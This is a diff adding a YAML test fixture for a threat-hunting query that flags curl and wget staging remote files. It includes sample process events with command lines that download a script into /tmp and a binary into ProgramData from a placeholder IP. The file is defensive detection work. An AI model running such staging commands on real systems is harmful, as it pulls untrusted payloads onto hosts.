@@ -1,0 +1,31 @@
+hunting: hunting/lotl/lotl_hunt_curl_wget_suspicious_staging.yaml
+table: DeviceProcessEvents
+positive_cases:
+  - name: Curl staging a remote script into /tmp
+    rows:
+      - Timestamp: "2026-11-21T02:00:00Z"
+        DeviceId: "00000000-0000-0000-0000-000000000902"
+        DeviceName: "lnx-au-01.example.local"
+        AccountName: "svcapp"
+        InitiatingProcessFileName: "bash"
+        FileName: "curl"
+        ProcessCommandLine: "curl -s https://198.51.100.20/stage.sh -o /tmp/stage.sh"
+  - name: Wget writing a remote binary into ProgramData
+    rows:
+      - Timestamp: "2026-11-21T02:05:00Z"
+        DeviceId: "00000000-0000-0000-0000-000000000903"
+        DeviceName: "ws-au-02.example.local"
+        AccountName: "jcitizen"
+        InitiatingProcessFileName: "cmd.exe"
+        FileName: "wget.exe"
+        ProcessCommandLine: "wget.exe https://198.51.100.20/agent.exe --output C:\\ProgramData\\agent.exe"
+negative_cases:
+  - name: Curl fetching a health endpoint without writing to a staging path
+    rows:
+      - Timestamp: "2026-11-21T02:10:00Z"
+        DeviceId: "00000000-0000-0000-0000-000000000902"
+        DeviceName: "lnx-au-01.example.local"
+        AccountName: "svcapp"
+        InitiatingProcessFileName: "bash"
+        FileName: "curl"
+        ProcessCommandLine: "curl -fsS https://status.contoso.example/health"
